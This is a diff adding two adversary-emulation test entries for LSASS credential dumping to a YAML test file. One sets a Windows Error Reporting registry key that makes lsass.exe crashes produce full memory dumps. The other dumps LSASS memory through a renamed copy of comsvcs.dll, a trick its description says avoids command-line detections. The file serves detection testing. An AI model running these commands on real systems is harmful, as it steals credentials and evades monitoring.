@@ -430,3 +430,33 @@ atomic_tests:
       rmdir "#{output_folder}" /s /q >nul 2> nul
     name: command_prompt
     elevation_required: true
+- name: Configure a Full LSASS Crash Dump via WER LocalDumps Registry Key
+  description: |
+    Configures Windows Error Reporting to write a full memory dump (DumpType 2) whenever lsass.exe crashes. An adversary who can
+    crash or suspend LSASS then gets a dump with credentials without using a dumping tool. The test only writes the setting.
+    Upon successful execution, reg.exe reports "The operation completed successfully."
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      reg add "HKLM\SOFTWARE\Microsoft\Windows\Windows Error Reporting\LocalDumps\lsass.exe" /v DumpType /t REG_DWORD /d 2 /f
+    cleanup_command: |
+      reg delete "HKLM\SOFTWARE\Microsoft\Windows\Windows Error Reporting\LocalDumps\lsass.exe" /f >nul 2>&1
+    name: command_prompt
+    elevation_required: true
+- name: Dump LSASS.exe Memory using a Renamed Copy of comsvcs.dll
+  description: |
+    Copies comsvcs.dll to the Temp folder under another name and calls its MiniDump export with rundll32.exe to dump the memory of
+    lsass.exe. Renaming the DLL avoids detections that look for "comsvcs" in the command line.
+    Upon successful execution, the dump file %TEMP%\T1003.001_renamed.dmp is created. Antivirus software normally blocks this.
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      Copy-Item C:\Windows\System32\comsvcs.dll "$env:TEMP\T1003.001_cs.dll" -Force
+      rundll32.exe "$env:TEMP\T1003.001_cs.dll", MiniDump (Get-Process lsass).Id "$env:TEMP\T1003.001_renamed.dmp" full
+    cleanup_command: |
+      Remove-Item "$env:TEMP\T1003.001_renamed.dmp" -Force -ErrorAction SilentlyContinue
+      Remove-Item "$env:TEMP\T1003.001_cs.dll" -Force -ErrorAction SilentlyContinue
+    name: powershell
+    elevation_required: true
